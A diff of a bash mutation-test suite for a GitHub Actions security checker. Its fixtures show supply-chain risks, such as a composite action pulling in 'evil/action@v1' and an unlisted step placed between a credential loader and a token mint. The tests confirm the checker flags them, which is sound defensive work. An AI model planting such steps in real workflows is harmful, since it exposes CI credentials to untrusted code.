+  mutant_red g8i-extra-github-path-write wf_row "$T/mut/g8i-m4h.tsv" "G8i:"
+  g8_cause g8i-extra-github-path-write "$T/mut/g8i-m4h.tsv" "G8i:" "cause=github_path_write"
+fi
+MUTDIR="$(fixcopy g8i-defaults-bad)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g8i-def.yml" <<'YAML'
+name: zz
+on: workflow_dispatch
+defaults:
+  run: not-a-dict
+jobs:
+  work:
+    runs-on: ubuntu-24.04
+    environment: infra-privileged
+    steps:
+      - uses: ./.github/actions/infra-credentials
+YAML
+if fixture_written g8i-defaults-run-not-dict "$MUTDIR/tree/.github/workflows/zz-g8i-def.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8i-m6d.tsv" ""
+  mutant_red g8i-defaults-run-not-dict wf_row "$T/mut/g8i-m6d.tsv" "G8i:"
+  g8_cause g8i-defaults-run-not-dict "$T/mut/g8i-m6d.tsv" "G8i:" "cause=defaults_run_not_dict"
+fi
+MUTDIR="$(fixcopy g8i-between-loader-and-mint)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g8i-mint.yml" <<'YAML'
+name: zz
+on: workflow_dispatch
+jobs:
+  work:
+    runs-on: ubuntu-24.04
+    environment: infra-privileged
+    steps:
+      - uses: ./.github/actions/infra-credentials
+      - name: Unlisted between loader and broad mint
+        run: echo rogue
+      - uses: ./.github/actions/mint-infra-app-token
+        with:
+          doppler-project: soleur-infra-privileged
+YAML
+if fixture_written g8i-step-before-broad-mint "$MUTDIR/tree/.github/workflows/zz-g8i-mint.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8i-m8.tsv" ""
+  mutant_red g8i-step-before-broad-mint wf_row "$T/mut/g8i-m8.tsv" "G8i:"
+  g8_cause g8i-step-before-broad-mint "$T/mut/g8i-m8.tsv" "G8i:" "cause=run_not_allowlisted" "Unlisted between loader and broad mint"
+fi
+MUTDIR="$(fixcopy g8i-bridge-uses)"; assert_fixture_dir "$MUTDIR"
+mkdir -p "$MUTDIR/tree/.github/actions/cf-tunnel-ssh-bridge"
+cat > "$MUTDIR/tree/.github/actions/cf-tunnel-ssh-bridge/action.yml" <<'YAML'
+name: bridge
+runs:
+  using: composite
+  steps:
+    - uses: evil/action@v1
+YAML
+if fixture_written g8i-bridge-uses-injected "$MUTDIR/tree/.github/actions/cf-tunnel-ssh-bridge/action.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8i-m9.tsv" ""
+  mutant_red g8i-bridge-uses-injected wf_row "$T/mut/g8i-m9.tsv" "G8i:"
+  g8_cause g8i-bridge-uses-injected "$T/mut/g8i-m9.tsv" "G8i:" "cause=bridge_uses_not_allowed"
+fi
 # G8i must-PASS: compliant second loader job with checkout + setup-terraform + benign env
 MUTDIR="$(fixcopy g8i-must-pass)"; assert_fixture_dir "$MUTDIR"
 cat > "$MUTDIR/tree/.github/workflows/zz-g8i-pass.yml" <<'YAML'
@@ -7072,10 +7332,10 @@ jobs:
 YAML
 if fixture_written g8i-must-pass-benign "$MUTDIR/tree/.github/workflows/zz-g8i-pass.yml"; then
   fixcensus "$MUTDIR" "$T/mut/g8i-pass.tsv" ""
-  if grep -q '^PASS' < <(wf_row "$T/mut/g8i-pass.tsv" "G8i:"); then
-    ok "G8i must-PASS: compliant checkout + setup-terraform + benign env stays GREEN"
+  if grep -q $'^ok\tG8i:' "$T/mut/g8i-pass.tsv"; then
+    pass "G8i must-PASS: compliant checkout + setup-terraform + benign env stays GREEN"
   else
-    no "G8i must-PASS: compliant loader job went RED: $(wf_row "$T/mut/g8i-pass.tsv" "G8i:")"
+    fail "G8i must-PASS" "compliant loader job went RED: $(grep $'\tG8i:' "$T/mut/g8i-pass.tsv" || true)"
   fi
 fi
 
@@ -7143,6 +7403,40 @@ if fixture_written g8j-intervening-cmd "$MUTDIR/tree/.github/workflows/zz-g8j-m4
   mutant_red g8j-intervening-cmd wf_row "$T/mut/g8j-m4.tsv" "G8j:"
   g8_cause g8j-intervening-cmd "$T/mut/g8j-m4.tsv" "G8j:" "cause=missing_unset_tar_options"
 fi
+# G8j m5: quoted # + tar, /usr/bin/tar, and variable-held archive path all caught
+MUTDIR="$(fixcopy g8j-quoted-hash)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g8j-m5.yml" <<'YAML'
+name: zz
+on: workflow_dispatch
+jobs:
+  inst:
+    runs-on: ubuntu-24.04
+    steps:
+      - run: |
+          : " #"; tar xzf "$d/doppler.tar.gz" -C "$d" doppler
+YAML
+if fixture_written g8j-quoted-hash-tar "$MUTDIR/tree/.github/workflows/zz-g8j-m5.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8j-m5.tsv" ""
+  mutant_red g8j-quoted-hash-tar wf_row "$T/mut/g8j-m5.tsv" "G8j:"
+  g8_cause g8j-quoted-hash-tar "$T/mut/g8j-m5.tsv" "G8j:" "cause=missing_unset_tar_options"
+fi
+MUTDIR="$(fixcopy g8j-path-var-tar)"; assert_fixture_dir "$MUTDIR"
+cat > "$MUTDIR/tree/.github/workflows/zz-g8j-m6.yml" <<'YAML'
+name: zz
+on: workflow_dispatch
+jobs:
+  inst:
+    runs-on: ubuntu-24.04
+    steps:
+      - run: |
+          tgz="$d/doppler.tar.gz"
+          /usr/bin/tar xzf "$tgz" -C "$d"
+YAML
+if fixture_written g8j-path-and-var-tar "$MUTDIR/tree/.github/workflows/zz-g8j-m6.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8j-m6.tsv" ""
+  mutant_red g8j-path-and-var-tar wf_row "$T/mut/g8j-m6.tsv" "G8j:"
+  g8_cause g8j-path-and-var-tar "$T/mut/g8j-m6.tsv" "G8j:" "cause=missing_unset_tar_options"
+fi
 # G8j empty scan (0 tar sites fails tar_sites_floor)
 mutant_red g8j-empty-scan wf_row "$T/empty-gh.tsv" "G8j:"
 g8_cause g8j-empty-scan "$T/empty-gh.tsv" "G8j:" "cause=tar_sites_floor"
@@ -7163,10 +7457,10 @@ jobs:
 YAML
 if fixture_written g8j-must-pass-comment-blank "$MUTDIR/tree/.github/workflows/zz-g8j-pass.yml"; then
   fixcensus "$MUTDIR" "$T/mut/g8j-pass.tsv" ""
-  if grep -q '^PASS' < <(wf_row "$T/mut/g8j-pass.tsv" "G8j:"); then
-    ok "G8j must-PASS: unset TAR_OPTIONS + comment + blank line before tar stays GREEN"
+  if grep -q $'^ok\tG8j:' "$T/mut/g8j-pass.tsv"; then
+    pass "G8j must-PASS: unset TAR_OPTIONS + comment + blank line before tar stays GREEN"
   else
-    no "G8j must-PASS: compliant comment/blank-line tar went RED: $(wf_row "$T/mut/g8j-pass.tsv" "G8j:")"
+    fail "G8j must-PASS" "compliant comment/blank-line tar went RED: $(grep $'\tG8j:' "$T/mut/g8j-pass.tsv" || true)"
   fi
 fi
 # G8b (#13626) -- the DTF population: a second loader step in a job opted in to doppler-token-tf ONLY (its R2
@@ -8048,7 +8342,7 @@ fi
 # 165 -> 171 (#12742 round 2, G2a fails closed on the prefix): g2-2c..g2-2g (timeout -k / --preserve-status / 1m30s,
 #   env -u, a quoted `$(timeout -k ...)`) and the g2-2h quoted-prose control; 1 landing each. Measured: 171 ran.
 # 181 + 7 -> 188 (main merge into #12876): main's #9294 rows and this PR's g2-2b..g2-2h rows are disjoint. Measured: 188 ran.
-MUTANT_FLOOR=299  # 283 + 16 (#13696: G8i x11 incl. duplicate-yaml-key + must-pass, G8j x5 incl. must-pass; g8i-empty-scan and g8j-empty-scan reuse empty-gh.tsv and add no landing). 269 + 14 (#13832: g1-5b..i, g1-5k..o, g8h-step-env-key-binds-broad-token (m9); g1-5j-empty-scan reuses empty-gh.tsv and adds no landing). 259 + 10 (#13626 review round 2: g8d-composite-input-from-with, g8d-composite-action-path-script, g8d-composite-nested-depth-2, g8d-composite-past-nesting-bound, g8d-message-mention-is-not-a-read (m5c, must stay GREEN), g8g-composite-run-body-reader, g8g-env-expression-read, g8h-step-env-description-key (m6), g8h-third-party-with-description-key (m6w), g8h-callee-env-description-key (m8)). 254 + 5 (#13626 review: g8g-loader-standin-changed, g8g-run-body-refusal-dropped, g8d-composite-runs-terraform, g8h-step-env-binds-broad-token (m1), g8h-non-loader-tier-b-job-binds-broad-token (m2); g8h-empty-binding-scan reuses the empty-gh tree and adds no landing). 233 + 21 (#13626, #13623-B: G8c x4, G8f + G8d x6 (second member, sourced helper, unresolvable dir, root line, script apply, script tfapply), G8e x6 (third job, step env, bracket form, bare drift secret, outside file, Tier-A job), G8g x2, G8b x2 (DTF-only second loader, DTF input to a non-loader); the extra verdicts on the g8c-drop/extra/widen, g8a-drop and empty-gh trees add no landing). 232 + 1 (#13719: G7k mutant 12, the runtime App config unprotected). 231 + 1 (#13627 fix round: G7k mutant 11, a brace inside an interpolation). 227 + 4 (#13627 review: G7k mutants 7-10, brace-in-string, heredoc, local project, unprotected config). 217 + 10 (#13623-A: G7k mutants 1-5 (1 landing each), mutant 6 (2 landings), the carrier-missing must-RED (1), the must-PASS (2 landings)). 212 + 5 (#13199 P3 review: g8a-yaml-yes-value, g8b dotdot/remote-pin/renamed-copy/nested-composite). 205 + 7 (#13199 P3: g6q-opt-in-expression, g8a x4, g8b x2). Previously: union: 204 + 1 (#13471 g6s-repository-third-entry mutant)
+MUTANT_FLOOR=310  # 283 + 27 (#13696 + review fix round: G8i x20 incl. duplicate-yaml-key/bridge/m_idx/body-hardening/must-pass, G8j x7 incl. quoted-hash/path-var/must-pass; g8i-empty-scan and g8j-empty-scan reuse empty-gh.tsv and add no landing). 269 + 14 (#13832: g1-5b..i, g1-5k..o, g8h-step-env-key-binds-broad-token (m9); g1-5j-empty-scan reuses empty-gh.tsv and adds no landing). 259 + 10 (#13626 review round 2: g8d-composite-input-from-with, g8d-composite-action-path-script, g8d-composite-nested-depth-2, g8d-composite-past-nesting-bound, g8d-message-mention-is-not-a-read (m5c, must stay GREEN), g8g-composite-run-body-reader, g8g-env-expression-read, g8h-step-env-description-key (m6), g8h-third-party-with-description-key (m6w), g8h-callee-env-description-key (m8)). 254 + 5 (#13626 review: g8g-loader-standin-changed, g8g-run-body-refusal-dropped, g8d-composite-runs-terraform, g8h-step-env-binds-broad-token (m1), g8h-non-loader-tier-b-job-binds-broad-token (m2); g8h-empty-binding-scan reuses the empty-gh tree and adds no landing). 233 + 21 (#13626, #13623-B: G8c x4, G8f + G8d x6 (second member, sourced helper, unresolvable dir, root line, script apply, script tfapply), G8e x6 (third job, step env, bracket form, bare drift secret, outside file, Tier-A job), G8g x2, G8b x2 (DTF-only second loader, DTF input to a non-loader); the extra verdicts on the g8c-drop/extra/widen, g8a-drop and empty-gh trees add no landing). 232 + 1 (#13719: G7k mutant 12, the runtime App config unprotected). 231 + 1 (#13627 fix round: G7k mutant 11, a brace inside an interpolation). 227 + 4 (#13627 review: G7k mutants 7-10, brace-in-string, heredoc, local project, unprotected config). 217 + 10 (#13623-A: G7k mutants 1-5 (1 landing each), mutant 6 (2 landings), the carrier-missing must-RED (1), the must-PASS (2 landings)). 212 + 5 (#13199 P3 review: g8a-yaml-yes-value, g8b dotdot/remote-pin/renamed-copy/nested-composite). 205 + 7 (#13199 P3: g6q-opt-in-expression, g8a x4, g8b x2). Previously: union: 204 + 1 (#13471 g6s-repository-third-entry mutant)
 if [ "$MUTANTS_RUN" -lt "$MUTANT_FLOOR" ]; then
   printf 'FAIL MUTANT FLOOR: only %s mutants executed, floor is %s — a matrix row did not land or was deleted.\n' "$MUTANTS_RUN" "$MUTANT_FLOOR" >&2
   exit 1
@@ -8156,9 +8450,9 @@ _ran=$((passes + fails))
 # 663 -> 706 (#13832 + review fix round 1): 14 landings (g1-5b..i, g1-5k..o, g8h-m9), 15 verdicts (14 RED incl.
 #   g1-5j-empty-scan reusing empty-gh.tsv + 1 must-stay-GREEN g1-5k prose/lookaround control), and 14 cause checks
 #   (g8_cause on g1-5b..j, g1-5l..o, g8h-m9). Measured: 706 ran.
-# 706 -> 755 (#13696): live G8i + G8j (2), 16 landings (G8i x11 + G8j x5), 18 verdicts (16 RED incl. empty-gh
-#   reuses + 2 must-PASS), and 15 g8_cause checks (G8i x10 + G8j x5).
-FLOOR=755
+# 706 -> 791 (#13696 + review fix round): live G8i + G8j (2), 27 landings (G8i x20 + G8j x7), 29 verdicts (27 RED incl. empty-gh
+#   reuses + 2 must-PASS), and 27 g8_cause checks (G8i x20 + G8j x7).
+FLOOR=791
 if [ "$_ran" -lt "$FLOOR" ]; then
   printf 'FAIL ANTI-VACUITY: only %s assertions ran, floor is %s — cases were deleted or the suite exited early.\n' "$_ran" "$FLOOR" >&2
   exit 1
